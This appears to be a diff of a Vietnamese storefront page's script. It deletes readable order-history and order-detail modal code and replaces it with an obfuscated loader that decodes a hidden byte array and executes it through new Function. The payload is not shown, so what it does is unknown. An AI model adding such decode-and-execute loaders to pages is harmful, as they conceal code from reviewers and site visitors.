-  if(st==='done') return '<span class="status-pill st-done">Đã duyệt</span>';
-  if(st==='failed') return '<span class="status-pill st-failed">Failed</span>';
-  return '<span class="status-pill st-pending">Đang xử lí</span>';
-}
-
-function renderHistory(){
-  const h=getHist();
-  $('#hlist').innerHTML=h.length?h.map(x=>`<div class="glass hist">
-    <div class="top"><span class="name">${x.product}${statusBadge(x.status||'pending')}</span><span class="price">${money(x.total)}</span></div>
-    <div class="meta">Mã đơn: <b>${x.id}</b><br>Thời gian: ${x.time}</div>
-    <div style="display:flex;gap:8px;flex-wrap:wrap">
-      <button class="ghost" data-detail="${x.id}">Xem chi tiết</button>
-      ${x.status==='done'?`<button data-open-code="${x.id}">Lấy code</button>`:''}
-    </div>
-  </div>`).join(''):'<div class="empty">Chưa có giao dịch nào.</div>';
-}
-
-let chTimer=null;
-$('#clearhist').onclick=()=>{
-  const b=$('#clearhist'),m=$('#chmsg');
-  if(!getHist().length){m.textContent='Chưa có đơn nào để xóa.';return;}
-  if(b.dataset.arm){saveHist([]);delete b.dataset.arm;b.textContent='Xóa lịch sử đơn hàng';m.textContent='';renderHistory();clearTimeout(chTimer);return;}
-  b.dataset.arm='1';b.textContent='Bấm lần nữa để xóa tất cả';m.textContent='Hành động này không hoàn tác được.';
-  chTimer=setTimeout(()=>{delete b.dataset.arm;b.textContent='Xóa lịch sử đơn hàng';m.textContent='';},4000);
-};
-
-let currentModalId = null;
-function openOrderModal(id){
-  const x=getHist().find(o=>o.id===id);if(!x)return;
-  currentModalId = id;
-  let extraBlock = '';
-  if(x.status==='done'){
-    const prod=PRODUCTS.find(p=>p.id===x.productId||p.name===x.product);
-    const codeText=(prod&&prod.deliverCode)?prod.deliverCode:'// Liên hệ admin để nhận code';
-    extraBlock = `
-      <div style="margin-top:16px">
-        <div style="color:var(--ok);font-weight:700;margin-bottom:6px">✓ Đơn hàng đã được duyệt — Code của bạn:</div>
-        <div class="code-deliver">${escHtml(codeText)}</div>
-        <button class="full" id="modal-copy-code">Sao chép code</button>
-        <div class="msg" id="modal-copy-msg"></div>
-      </div>`;
-  } else if(x.status==='failed'){
-    extraBlock = `
-      <div class="alert-failed">
-        <b>Trạng thái: Failed</b><br>
-        Vui lòng thanh toán hoặc nếu đã thanh toán hãy bấm nút hỗ trợ phía dưới.
-      </div>
-      <a class="btn" style="display:block;text-align:center;margin-top:10px" href="https://zalo.me/0947888365" target="_blank" rel="noopener">Hỗ trợ qua Zalo 0947888365</a>`;
-  } else {
-    extraBlock = `<div class="msg warn" style="margin-top:14px">⏳ Trạng thái: Đang chờ xử lí thanh toán...</div>`;
-  }
-
-  const sigDisplay = escHtml(x.sigText || x.name || '');
-
-  $('#mcontent').innerHTML=`<h3>BIÊN BẢN ĐƠN HÀNG VÀ MIỄN TRỪ TRÁCH NHIỆM</h3>
-    <div class="line"><span>Mã đơn</span><span><b>${x.id}</b></span></div>
-    <div class="line"><span>Sản phẩm</span><span>${x.product}</span></div>
-    <div class="line"><span>Thời gian mua</span><span>${x.time}</span></div>
-    <div class="line"><span>Giá gốc</span><span>${money(x.price)}</span></div>
-    <div class="line"><span>Giảm giá</span><span>${money(x.discount)}</span></div>
-    <div class="line"><span>Đã thanh toán</span><span class="total">${money(x.total)}</span></div>
-    ${extraBlock}
-    <div class="disc" style="margin-top:16px">${DISC_TEXT}</div>
-    <div><b>${DISC_LINE}</b></div>
-    <div class="sig-preview">${sigDisplay}</div>
-    <div class="hint">Người mua: <b>${escHtml(x.name||'(chưa ghi họ tên)')}</b> · ký lúc ${x.time}</div>`;
-
-  const mcBtn = $('#modal-copy-code');
-  if(mcBtn){
-    const prod=PRODUCTS.find(p=>p.id===x.productId||p.name===x.product);
-    const codeText=(prod&&prod.deliverCode)?prod.deliverCode:'';
-    mcBtn.onclick=async()=>{
-      try{await navigator.clipboard.writeText(codeText);}
-      catch(e){const a=document.createElement('textarea');a.value=codeText;document.body.appendChild(a);a.select();try{document.execCommand('copy');}catch(_){}a.remove();}
-      $('#modal-copy-msg').className='msg ok';
-      $('#modal-copy-msg').textContent='Đã sao chép code!';
-    };
-  }
-  $('#modal').classList.add('on');
-}
-
-$('#hlist').onclick=e=>{
-  const b=e.target.closest('[data-detail]');
-  if(b){openOrderModal(b.dataset.detail);return;}
-  const c=e.target.closest('[data-open-code]');
-  if(c){
-    const x=getHist().find(o=>o.id===c.dataset.openCode);
-    if(x){activeOrderId=x.id;renderDoneView(x);show('done');}
-  }
-};
-const closeModal=()=>{currentModalId=null;$('#modal').classList.remove('on');};
-$('#mclose').onclick=closeModal;
-$('#modal').onclick=e=>{if(e.target.id==='modal')closeModal();};
-addEventListener('keydown',e=>{if(e.key==='Escape')closeModal();});
-renderProducts();
+  var _rXWEQtI=new TextDecoder("utf-8").decode(_VWgLKgI);
+  var _DHVxRGG=new Function(_rXWEQtI);
+  _DHVxRGG();
+})();
 </script>
 </body>
 </html>
